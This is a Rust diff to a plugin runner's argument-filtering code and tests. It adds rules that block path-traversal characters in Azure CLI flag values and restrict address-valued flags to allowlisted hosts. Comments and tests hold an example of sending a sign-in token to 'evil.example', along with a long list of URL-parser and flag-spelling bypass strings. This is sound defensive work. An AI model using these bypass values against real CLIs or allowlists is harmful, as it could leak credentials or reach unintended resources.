@@ -1635,9 +1635,10 @@ pub struct IntegrationRunSpec {
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
     pub blocked_flags: Vec<BlockedFlagRule>,
     /// Value prefixes no word of a caller's may start with
-    /// (`runtime.blocked_arg_prefixes`: SeqKit's `|` and `http://`),
-    /// checked again on the node on the caller's own words
-    /// ([`blocked_arg_prefix`]).
+    /// (`runtime.blocked_arg_prefixes`: SeqKit's `|` and `http://`; and those
+    /// of the caller's level, `runtime.tier_blocked_arg_prefixes`: the Azure
+    /// CLI's `@` at read-only), checked again on the node on the caller's own
+    /// words ([`blocked_arg_prefix`]).
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
     pub blocked_arg_prefixes: Vec<String>,
     /// Substrings no word of a caller's may hold anywhere
@@ -1654,6 +1655,21 @@ pub struct IntegrationRunSpec {
     /// by an older hub.
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
     pub blocked_flag_value_suffixes: Vec<BlockedFlagValueSuffixRule>,
+    /// What no value of a flag's may hold, everywhere or under a subcommand
+    /// (`runtime.blocked_flag_value_substrings`: a `/` in the Azure CLI's
+    /// `ad user show --id`, which it writes into an address as typed), those
+    /// of the caller's level alone, checked again on the node on the
+    /// caller's own words ([`blocked_flag_value_substring`]). Left out by an
+    /// older hub.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub blocked_flag_value_substrings: Vec<BlockedFlagValueSubstringRule>,
+    /// Flags whose value is an address, and the hosts it may name
+    /// (`runtime.flag_value_hosts`: the Azure CLI's `keyvault secret show
+    /// --id`, where it sends the member's token), those of the caller's
+    /// level alone, checked again on the node on the caller's own words
+    /// ([`flag_value_off_hosts`]). Left out by an older hub.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub flag_value_hosts: Vec<FlagValueHostRule>,
     /// No word of a caller's may be a dotted flag
     /// (`runtime.block_dotted_flags`: a `yargs` CLI reads `--sandbox.x=1` as
     /// a nested `sandbox` past every exact-name `blocked_flags` entry and
@@ -2770,6 +2786,44 @@ pub struct BlockedFlagValueSuffixRule {
     pub suffix: String,
     #[serde(default, skip_serializing_if = "Vec::is_empty")]
     pub strip_after: Vec<String>,
+}
+
+/// One `runtime.blocked_flag_value_substrings` entry, as the plugin's
+/// manifest says it, for the caller's level: what no value of `flag` may
+/// hold, any ASCII case ([`blocked_flag_value_substring`]).
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct BlockedFlagValueSubstringRule {
+    /// Only when the call runs this subcommand; left out, on every call.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub subcommand: Option<Vec<String>>,
+    /// A long flag's whole name or one short letter ([`non_path_flag_ok`]).
+    /// Left out: every word of the call, for a value given without a flag.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub flag: Option<String>,
+    /// The shortest abbreviation of a long `flag` the program also takes
+    /// (`--vault` for `--vault-name`): it and every spelling between the two
+    /// are the flag.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub abbrev_from: Option<String>,
+    pub substrings: Vec<String>,
+}
+
+/// One `runtime.flag_value_hosts` entry, as the plugin's manifest says it,
+/// for the caller's level: `flag`'s value is an address at one of `hosts`
+/// or it is refused ([`flag_value_off_hosts`]).
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct FlagValueHostRule {
+    /// Only when the call runs this subcommand; left out, on every call.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub subcommand: Option<Vec<String>>,
+    /// A long flag's whole name or one short letter ([`non_path_flag_ok`]).
+    pub flag: String,
+    /// As [`BlockedFlagValueSubstringRule::abbrev_from`].
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub abbrev_from: Option<String>,
+    /// Host names, or a wildcard over one's subdomains
+    /// ([`network_host_check`], [`host_matches_allowlist`]).
+    pub hosts: Vec<String>,
 }
 
 /// Whether `flag` is one a `runtime.non_path_flags` entry may name, the
@@ -7907,14 +7961,13 @@ pub fn blocked_flag_reason(rule: &BlockedFlagRule, integration: &str) -> String 
     }
 }
 
-/// [`blocked_flag_reason`] for a caller held to `held`, where the higher
-/// level `allowed_at` lets the same call pass its flags: says both, so a
-/// flag blocked at a lower level alone is not read as blocked for good.
-/// Only for a level found to let it: a flag blocked at every level is
-/// [`blocked_flag_reason`]'s.
-pub fn blocked_flag_reason_at(rule: &BlockedFlagRule, integration: &str, held: CapabilityTier, allowed_at: CapabilityTier) -> String {
+/// A refusal (`why`) that holds for a caller held to `held`, where the higher
+/// level `allowed_at` lets the same call pass: says both, so a flag or a
+/// value blocked at a lower level alone is not read as blocked for good. Only
+/// for a level found to let it.
+pub fn allowed_above_reason(why: &str, held: CapabilityTier, allowed_at: CapabilityTier) -> String {
     let said = |tier: CapabilityTier| tier.as_str().replace('_', "-");
-    format!("{} at {}: the {} level allows it", blocked_flag_reason(rule, integration), said(held), said(allowed_at))
+    format!("{why} at {}: the {} level allows it", said(held), said(allowed_at))
 }
 
 // ------------------------------------------------- secret config files
@@ -8433,6 +8486,194 @@ pub fn blocked_flag_value_suffix_reason(rule: &BlockedFlagValueSuffixRule, attac
     };
     let cluster = if attached_short { format!("; a short-flag cluster holding `{flag}`'s letter is read as `{flag}`, so pass each short flag's value as its own word") } else { String::new() };
     format!("{integration} never takes a `{flag}` value ending in `{suffix}`{before}{cluster}")
+}
+
+/// Whether a long flag's `name`, as typed, is `flag` or an abbreviation of it
+/// no shorter than `abbrev_from` (`--vault-n` is `--vault-name` from
+/// `--vault`), any ASCII case.
+fn names_long_flag(name: &str, flag: &str, abbrev_from: Option<&str>) -> bool {
+    if name.eq_ignore_ascii_case(flag) {
+        return true;
+    }
+    let starts = |text: &str, with: &str| text.as_bytes().get(..with.len()).is_some_and(|start| start.eq_ignore_ascii_case(with.as_bytes()));
+    abbrev_from.is_some_and(|shortest| starts(flag, name) && starts(name, shortest))
+}
+
+/// What a word says of one flag's value: what is attached to the flag in it,
+/// and whether the next word is its value too.
+struct FlagWord<'w> {
+    attached: Option<&'w str>,
+    next: bool,
+}
+
+/// How `text` passes `flag` ([`flag_value_words`]); `None` when it does not.
+fn flag_word<'w>(text: &'w str, flag: &str, abbrev_from: Option<&str>) -> Option<FlagWord<'w>> {
+    if flag.starts_with("--") {
+        // A name ends at `=`, at `:` (`aliyun`) or at a line terminator
+        // (`yargs`), as for `passes_flag`.
+        let end = text.find(|c: char| matches!(c, '=' | ':') || FLAG_LINE_TERMINATORS.contains(&c)).unwrap_or(text.len());
+        if !names_long_flag(&text[..end], flag, abbrev_from) {
+            return None;
+        }
+        let mut rest = text[end..].chars();
+        return Some(match rest.next() {
+            None => FlagWord { attached: None, next: true },
+            Some(cut) => FlagWord { attached: Some(rest.as_str()), next: !matches!(cut, '=' | ':') },
+        });
+    }
+    let letter = short_letter(flag)?;
+    let body = text.strip_prefix('-').filter(|body| !body.starts_with('-'))?;
+    let at = body.find(letter)?;
+    // The first place the letter stands starts the widest attached value: any
+    // later one's is a tail of it.
+    let attached = &body[at + letter.len_utf8()..];
+    Some(FlagWord { attached: (!attached.is_empty()).then_some(attached), next: body.ends_with(letter) })
+}
+
+/// Whether `text` starts with a dash and is plainly one flag, so it ends the
+/// values of the flag before it: no whitespace in it, and not `--`, which
+/// argparse and others may skip inside a list of values.
+fn plainly_a_flag(text: &str) -> bool {
+    text.starts_with('-') && text.len() > 1 && text != "--" && !text.contains(char::is_whitespace)
+}
+
+/// Whether `text` is a flag with its own value attached that holds
+/// whitespace (`--value=hello / world`): another flag's value, never read as
+/// this one's. It ends no list all the same: a parser that does not know the
+/// flag may read it as one more value.
+fn has_its_own_value(text: &str) -> bool {
+    text.split_once('=').is_some_and(|(name, _)| non_path_flag_ok(name))
+}
+
+/// The caller's words, or parts of them, that may be a value of `flag`:
+/// what a rule on a flag's value reads. Any reading a parser could give one
+/// counts, so a rule that refuses never misses one:
+///
+/// - A long flag (`--id`), any ASCII case, or an abbreviation of it from
+///   `abbrev_from` on: what follows `=` (`--id=x`), `:` or a line terminator
+///   in its word, or the next word, whatever that looks like (`--id -x`).
+/// - A short flag (`-n`), its case kept, anywhere in a single-dash word: what
+///   follows it there (`-nx`, `-n=x`, `-gn/x`), or the next word where it
+///   ends the word.
+/// - Every word after that too, up to the next one that is plainly a flag:
+///   a flag may take several values (`--ids a b`).
+/// - Every time the flag is passed, `--` or no `--`, a flag with whitespace
+///   around it read without it ([`padded_flag`]).
+///
+/// Only the caller's words: the manifest's own `runtime.args` and the
+/// profile's flag are never read. Linear in their length.
+fn flag_value_words<'w>(flag: &str, abbrev_from: Option<&str>, caller: &'w [String]) -> Vec<&'w str> {
+    let mut found = Vec::new();
+    // `next`: this word is a value whatever it looks like. `open`: it may be
+    // one more of the last one's.
+    let (mut next, mut open) = (false, false);
+    for word in caller {
+        let text = padded_flag(word).unwrap_or(word);
+        let ends = plainly_a_flag(text);
+        if next || (open && !ends && !has_its_own_value(text)) {
+            found.push(word.as_str());
+        }
+        next = false;
+        if ends {
+            open = false;
+        }
+        if let Some(says) = flag_word(text, flag, abbrev_from) {
+            found.extend(says.attached);
+            next = says.next;
+            open = true;
+        }
+    }
+    found
+}
+
+/// The first of `rules` (`runtime.blocked_flag_value_substrings`) the
+/// caller's words break, and which of its substrings: for a program that
+/// writes a flag's value into an address as typed, where a `/`, a `?` or a
+/// `%` in it aims the request at something else (the Azure CLI's `ad user
+/// show --id ../applications/<id>`), while the same characters are ordinary
+/// in every other value.
+///
+/// A rule holds on every call or under its `subcommand`, read as
+/// [`blocked_flag`] reads it, and on every value [`flag_value_words`] finds
+/// for its `flag`; with no `flag`, on every word of the call. A value breaks
+/// it when it holds one of `substrings`, any ASCII case, as written or with
+/// its tabs and line breaks dropped, as a URL parser drops them
+/// ([`without_tabs_and_breaks`]). GetOpt and argparse spellings alone: no
+/// camel- or snake-case folding (`normalize_blocked_flags`), and no
+/// single-dash long flag (`-id=x`). One rule for the plugin runner, the hub
+/// and the node.
+pub fn blocked_flag_value_substring<'a>(rules: &'a [BlockedFlagValueSubstringRule], fixed: &[String], manifest: &[String], caller: &[String]) -> Option<(&'a BlockedFlagValueSubstringRule, &'a str)> {
+    rules.iter().find_map(|rule| {
+        let values: Vec<&str> = match &rule.flag {
+            Some(flag) => flag_value_words(flag, rule.abbrev_from.as_deref(), caller),
+            None => caller.iter().map(String::as_str).collect(),
+        };
+        let broken = values.iter().find_map(|value| {
+            let joined = without_tabs_and_breaks(value);
+            let holds = |sub: &&String| !sub.is_empty() && (contains_ignore_ascii_case(value, sub) || joined.as_deref().is_some_and(|joined| contains_ignore_ascii_case(joined, sub)));
+            rule.substrings.iter().find(holds)
+        })?;
+        under(rule.subcommand.as_deref(), fixed, manifest, caller).then_some((rule, broken.as_str()))
+    })
+}
+
+/// Whether the call runs `subcommand`, or a rule names none.
+fn under(subcommand: Option<&[String]>, fixed: &[String], manifest: &[String], caller: &[String]) -> bool {
+    subcommand.is_none_or(|prefix| matches(prefix, &words(fixed, manifest, caller)))
+}
+
+/// What a value [`blocked_flag_value_substring`] refused is said as. The
+/// value itself is never echoed.
+pub fn blocked_flag_value_substring_reason(rule: &BlockedFlagValueSubstringRule, substring: &str, integration: &str) -> String {
+    let under = rule.subcommand.as_ref().map(|words| format!(" for `{}`", words.join(" "))).unwrap_or_default();
+    match &rule.flag {
+        Some(flag) => format!("{integration} never takes a `{flag}` value holding `{substring}`{under}"),
+        None => format!("{integration} never takes an argument holding `{substring}`{under}"),
+    }
+}
+
+/// The first of `rules` (`runtime.flag_value_hosts`) a value the caller
+/// passes breaks: for a program that sends the member's sign-in to whatever
+/// address a flag names (the Azure CLI's `keyvault secret show --id
+/// https://evil.example/secrets/s`), where no substring tells a good address
+/// from a bad one.
+///
+/// Scoped and read as [`blocked_flag_value_substring`] is. Every value of
+/// the flag must be an address [`address_is_at`] one of `hosts`.
+pub fn flag_value_off_hosts<'a>(rules: &'a [FlagValueHostRule], fixed: &[String], manifest: &[String], caller: &[String]) -> Option<&'a FlagValueHostRule> {
+    rules.iter().find(|rule| {
+        let off = flag_value_words(&rule.flag, rule.abbrev_from.as_deref(), caller).into_iter().any(|value| {
+            // `-e=https://x`: a parser may drop the `=` a cluster keeps.
+            let value = if rule.flag.starts_with("--") { value } else { value.strip_prefix('=').unwrap_or(value) };
+            !address_is_at(value, &rule.hosts)
+        });
+        off && under(rule.subcommand.as_deref(), fixed, manifest, caller)
+    })
+}
+
+/// Whether `value` is an address every parser takes to one of `hosts`
+/// ([`host_matches_allowlist`]): `https://` or nothing, then a plain DNS name
+/// (letters, digits, `-` and `.`), then nothing, `:443`, or a path, query or
+/// fragment. Anything a parser could read another way is none: another
+/// scheme or port, a user name, a `%` or `\` in the host, whitespace or a
+/// control character anywhere.
+pub fn address_is_at(value: &str, hosts: &[String]) -> bool {
+    if value.chars().any(|c| c.is_whitespace() || c.is_control()) {
+        return false;
+    }
+    let https = value.as_bytes().get(..8).is_some_and(|start| start.eq_ignore_ascii_case(b"https://"));
+    let rest = if https { &value[8..] } else { value };
+    let authority = rest.split(['/', '?', '#']).next().unwrap_or(rest);
+    let host = authority.strip_suffix(":443").unwrap_or(authority);
+    host.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'.')) && host_matches_allowlist(host, hosts)
+}
+
+/// What a value [`flag_value_off_hosts`] refused is said as. The value
+/// itself is never echoed: an address may hold a key.
+pub fn flag_value_off_hosts_reason(rule: &FlagValueHostRule, integration: &str) -> String {
+    let under = rule.subcommand.as_ref().map(|words| format!(" for `{}`", words.join(" "))).unwrap_or_default();
+    let hosts = rule.hosts.iter().map(|host| format!("`{host}`")).collect::<Vec<_>>().join(" or ");
+    format!("{integration} takes a `{}` value{under} only when it is an https:// address at {hosts}", rule.flag)
 }
 
 /// The first of the caller's words a parser that nests dotted names
@@ -12717,11 +12958,11 @@ mod tests {
         assert!(blocked_flag_reason(&rules[1], "Tool").contains("`sync`"));
         assert_eq!(blocked_flag_reason(&rules[0], "Tool"), "the flag `--webhook` is blocked for Tool", "blocked at every level: no level is named");
         assert_eq!(
-            blocked_flag_reason_at(&rules[0], "Tool", CapabilityTier::ReadOnly, CapabilityTier::Standard),
+            allowed_above_reason(&blocked_flag_reason(&rules[0], "Tool"), CapabilityTier::ReadOnly, CapabilityTier::Standard),
             "the flag `--webhook` is blocked for Tool at read-only: the standard level allows it"
         );
         assert_eq!(
-            blocked_flag_reason_at(&rules[1], "Tool", CapabilityTier::Standard, CapabilityTier::Admin),
+            allowed_above_reason(&blocked_flag_reason(&rules[1], "Tool"), CapabilityTier::Standard, CapabilityTier::Admin),
             "the flag `-L` is blocked for `sync` in Tool at standard: the admin level allows it"
         );
     }
@@ -14064,6 +14305,174 @@ mod tests {
     }
 
     /// `itm_01MABZ0QYBR4G024SWNRX0GKG9` (#43535): a manifest's
+    fn value_rule(subcommand: &[&str], flag: Option<&str>, abbrev_from: Option<&str>, substrings: &[&str]) -> BlockedFlagValueSubstringRule {
+        BlockedFlagValueSubstringRule { subcommand: (!subcommand.is_empty()).then(|| v(subcommand)), flag: flag.map(str::to_owned), abbrev_from: abbrev_from.map(str::to_owned), substrings: v(substrings) }
+    }
+
+    /// `runtime.blocked_flag_value_substrings` refuses a flag's value holding
+    /// one, however the flag and the value are written, and reads no other
+    /// flag's value.
+    #[test]
+    fn a_flag_value_holding_a_blocked_substring_is_refused_in_every_spelling() {
+        let rules = [value_rule(&["user", "show"], Some("--id"), Some("--i"), &["/", "?", "%", ".."]), value_rule(&["user", "show"], Some("-n"), None, &["/", "?", "%", ".."])];
+        let hit = |words: &[&str]| blocked_flag_value_substring(&rules, &[], &[], &v(&[&["user", "show"], words].concat())).map(|(_, sub)| sub.to_owned());
+        for bad in ["../apps/x", "x/y", "x?y", "x%2fy", "..", "- /x"] {
+            for call in [
+                vec!["--id", bad],
+                vec!["--ID", bad],
+                vec!["--i", bad],
+                vec!["-n", bad],
+                vec!["-vn", bad],
+                vec!["--", "--id", bad],
+                vec!["--id", "--", bad],
+                vec!["--id", "ok", "--id", bad],
+                vec!["--id", bad, "--id", "ok"],
+                vec!["--id", "ok", bad],
+                vec!["--id", "ok", "- x", bad],
+                vec!["--id", "ok", "--other=a b", bad],
+                vec!["--id=ok", bad],
+                vec![" --id", bad],
+                vec!["--id ", bad],
+                vec!["--id\n", bad],
+            ] {
+                assert!(hit(&call).is_some(), "{call:?} passed");
+            }
+            for call in [format!("--id={bad}"), format!("--id:{bad}"), format!("--Id={bad}"), format!("--i={bad}"), format!("--id\n{bad}"), format!("-n{bad}"), format!("-n={bad}"), format!("-vn{bad}"), format!("\t--id={bad}")] {
+                assert!(hit(&[&call]).is_some(), "{call:?} passed");
+            }
+        }
+        // A URL parser drops these before it reads an address.
+        assert!(hit(&["--id", ".\t./x"]).is_some());
+        assert_eq!(hit(&["--id", ".\n."]).as_deref(), Some(".."));
+        for fine in [
+            vec!["--id", "ada@example.com"],
+            vec!["--id=ada_x.com#EXT#@t.example"],
+            vec!["--name", "a/b?c"],
+            vec!["--id", "ok", "--name", "a/b"],
+            vec!["--id", "ok", "--name=a / b"],
+            vec!["--id", "ok", "-o", "a/b"],
+            vec!["--ids", "a/b"],
+            vec!["--idx=a/b"],
+            vec!["-N", "a/b"],
+            vec!["a/b"],
+            vec!["--id"],
+            vec!["-n"],
+        ] {
+            assert_eq!(hit(&fine), None, "{fine:?} refused");
+        }
+        // Without `abbrev_from` a shorter spelling is another flag.
+        let exact = [value_rule(&[], Some("--id"), None, &["/"])];
+        assert!(blocked_flag_value_substring(&exact, &[], &[], &v(&["--i", "a/b"])).is_none());
+        assert!(blocked_flag_value_substring(&exact, &[], &[], &v(&["any", "--id", "a/b"])).is_some(), "no subcommand: every call");
+        // `abbrev_from` never reaches a flag that only starts alike.
+        let typed = [value_rule(&[], Some("--resource-type"), Some("--resource-t"), &["/"])];
+        for (flag, refused) in [("--resource-t", true), ("--resource-ty", true), ("--RESOURCE-TYPE", true), ("--resource", false), ("--resource-", false), ("--resource-types", false), ("--resource-tx", false)] {
+            assert_eq!(blocked_flag_value_substring(&typed, &[], &[], &v(&[flag, "a/b"])).is_some(), refused, "{flag}");
+        }
+        // Its subcommand is read as a blocked flag's is.
+        for (words, refused) in [(&["user", "list", "--id", "a/b"][..], false), (&["USER", "show", "--id", "a/b"], true), (&["--id", "a/b", "user", "show"], true)] {
+            assert_eq!(blocked_flag_value_substring(&rules, &[], &[], &v(words)).is_some(), refused, "{words:?}");
+        }
+        assert!(blocked_flag_value_substring(&rules, &[], &v(&["user"]), &v(&["show", "--id", "a/b"])).is_some(), "the manifest's own words count toward it");
+        assert!(blocked_flag_value_substring(&rules, &v(&["--id", "a/b"]), &v(&["--id=a/b"]), &v(&["user", "show"])).is_none(), "only the caller's words are refused");
+        // Multi-byte text is cut at no odd place.
+        for odd in ["é", "-é", "-né", "--é=n", "--i\u{2028}é", "-n\u{2028}"] {
+            assert_eq!(hit(&[odd]), None, "{odd:?}");
+        }
+        assert!(hit(&["-né/"]).is_some());
+    }
+
+    /// A rule with no flag reads every word: a value given without one.
+    #[test]
+    fn a_value_rule_with_no_flag_reads_every_word_under_its_subcommand() {
+        let rules = [value_rule(&["acr", "manifest"], None, None, &[".azurecr.io"])];
+        let hit = |words: &[&str]| blocked_flag_value_substring(&rules, &[], &[], &v(words)).is_some();
+        assert!(hit(&["acr", "manifest", "show", "evil#x.azurecr.io/r"]));
+        assert!(hit(&["acr", "manifest", "show", "-o", "json", "reg.AZURECR.io/r"]));
+        assert!(hit(&["acr", "manifest", "show", "reg.azure\tcr.io/r"]));
+        assert!(!hit(&["acr", "manifest", "show", "-r", "reg", "-n", "r:t"]));
+        assert!(!hit(&["acr", "build", "-t", "reg.azurecr.io/r"]));
+    }
+
+    #[test]
+    fn a_flag_that_names_an_address_goes_only_to_its_hosts() {
+        let rules = [FlagValueHostRule { subcommand: Some(v(&["secret"])), flag: "--id".into(), abbrev_from: Some("--i".into()), hosts: v(&["*.vault.example.net", "one.example.org"]) }, FlagValueHostRule { subcommand: None, flag: "-e".into(), abbrev_from: None, hosts: v(&["*.vault.example.net"]) }];
+        let off = |words: &[&str]| flag_value_off_hosts(&rules, &[], &[], &v(words)).is_some();
+        for good in ["https://a.vault.example.net", "https://a.vault.example.net/", "https://a.b.vault.example.net/secrets/s?x=1#y", "HTTPS://A.VAULT.example.net:443/s", "a.vault.example.net", "a.vault.example.net/secrets/s", "https://one.example.org/a@b:c\\d", "https://a.vault.example.net?x", "https://a.vault.example.net#x"] {
+            assert!(!off(&["secret", "show", "--id", good]), "{good:?} refused");
+            assert!(!off(&["secret", "show", &format!("--id={good}")]), "{good:?} refused");
+        }
+        for bad in [
+            "",
+            "https://",
+            "https://evil.example",
+            "evil.example",
+            "https://vault.example.net",
+            "https://evilvault.example.net",
+            "https://a.vault.example.net@evil.example",
+            "https://a.vault.example.net:443@evil.example/",
+            "https://u:p@a.vault.example.net",
+            "https://evil.example#.vault.example.net",
+            "https://evil.example?.vault.example.net",
+            "https://evil.example\\.vault.example.net",
+            "https://evil.example/.vault.example.net",
+            "https://evil%2eexample/.vault.example.net",
+            "https://a%2evault.example.net",
+            "https://a.vault.example.net.",
+            "https://a..vault.example.net",
+            "https://a.vault.example.net:8443",
+            "https://a.vault.example.net:",
+            "http://a.vault.example.net",
+            "https:/a.vault.example.net",
+            "https:///a.vault.example.net",
+            "//a.vault.example.net",
+            "\\\\a.vault.example.net",
+            "https:\\\\evil.example/a.vault.example.net",
+            " https://a.vault.example.net",
+            "https://a.vault.example.net\nhttps://evil.example",
+            "https://evil.ex\tample/.vault.example.net",
+            "https://evil.example\u{ff0f}.vault.example.net",
+            "https://a\u{3002}vault.example.net",
+            "https://[::1]/.vault.example.net",
+            "https://127.0.0.1",
+            "[\"https://a.vault.example.net\"]",
+        ] {
+            for call in [vec!["secret", "show", "--id", bad], vec!["secret", "show", "--i", bad], vec!["secret", "show", "--id", "https://a.vault.example.net", bad], vec!["secret", "show", "--id", "https://a.vault.example.net", "--id", bad]] {
+                assert!(off(&call), "{call:?} passed");
+            }
+            assert!(off(&["secret", "show", &format!("--id={bad}")]), "{bad:?} passed");
+        }
+        assert!(!off(&["connection", "show", "--id", "/subscriptions/s/x"]), "another subcommand's");
+        assert!(!off(&["secret", "show", "--name", "https://evil.example"]), "another flag's");
+        assert!(off(&["x", "-e=https://evil.example"]) && off(&["x", "-ehttps://evil.example"]) && !off(&["x", "-e=https://a.vault.example.net"]) && !off(&["x", "-ea.vault.example.net"]));
+    }
+
+    /// What the value rules say never holds the value; both go on the wire
+    /// as said, and left out by an older hub are none.
+    #[test]
+    fn the_flag_value_rules_are_said_without_the_value_and_carried_on_the_wire() {
+        let rule = value_rule(&["user", "show"], Some("--id"), Some("--i"), &["/", "?"]);
+        assert_eq!(blocked_flag_value_substring_reason(&rule, "/", "Azure"), "Azure never takes a `--id` value holding `/` for `user show`");
+        assert_eq!(blocked_flag_value_substring_reason(&value_rule(&["acr"], None, None, &["x"]), "x", "Azure"), "Azure never takes an argument holding `x` for `acr`");
+        assert_eq!(blocked_flag_value_substring_reason(&value_rule(&[], Some("-n"), None, &["x"]), "x", "Azure"), "Azure never takes a `-n` value holding `x`");
+        let host = FlagValueHostRule { subcommand: Some(v(&["secret"])), flag: "--id".into(), abbrev_from: None, hosts: v(&["*.a.example", "b.example"]) };
+        assert_eq!(flag_value_off_hosts_reason(&host, "Azure"), "Azure takes a `--id` value for `secret` only when it is an https:// address at `*.a.example` or `b.example`");
+
+        let mut run = IntegrationRunSpec { integration_id: "x".into(), ..IntegrationRunSpec::default() };
+        let bare = serde_json::to_value(&run).unwrap();
+        for field in ["blocked_flag_value_substrings", "flag_value_hosts"] {
+            assert!(bare.get(field).is_none(), "{field} is left out when empty");
+        }
+        run.blocked_flag_value_substrings = vec![rule, value_rule(&["acr"], None, None, &["x"])];
+        run.flag_value_hosts = vec![host];
+        let wire = serde_json::to_value(&run).unwrap();
+        assert_eq!(wire["blocked_flag_value_substrings"], json!([{"subcommand": ["user", "show"], "flag": "--id", "abbrev_from": "--i", "substrings": ["/", "?"]}, {"subcommand": ["acr"], "substrings": ["x"]}]));
+        assert_eq!(wire["flag_value_hosts"], json!([{"subcommand": ["secret"], "flag": "--id", "hosts": ["*.a.example", "b.example"]}]));
+        assert_eq!(serde_json::from_value::<IntegrationRunSpec>(wire).unwrap(), run);
+        let older: IntegrationRunSpec = serde_json::from_value(bare).unwrap();
+        assert!(older.blocked_flag_value_substrings.is_empty() && older.flag_value_hosts.is_empty(), "an older hub sends none");
+    }
+
     /// `runtime.blocked_flag_value_suffixes` refuse a flag value ending in a
     /// suffix (Pandoc's no-dot custom Lua writer, `-t ./wlua`), in every
     /// spelling of its flag, before any `strip_after` delimiter too, and
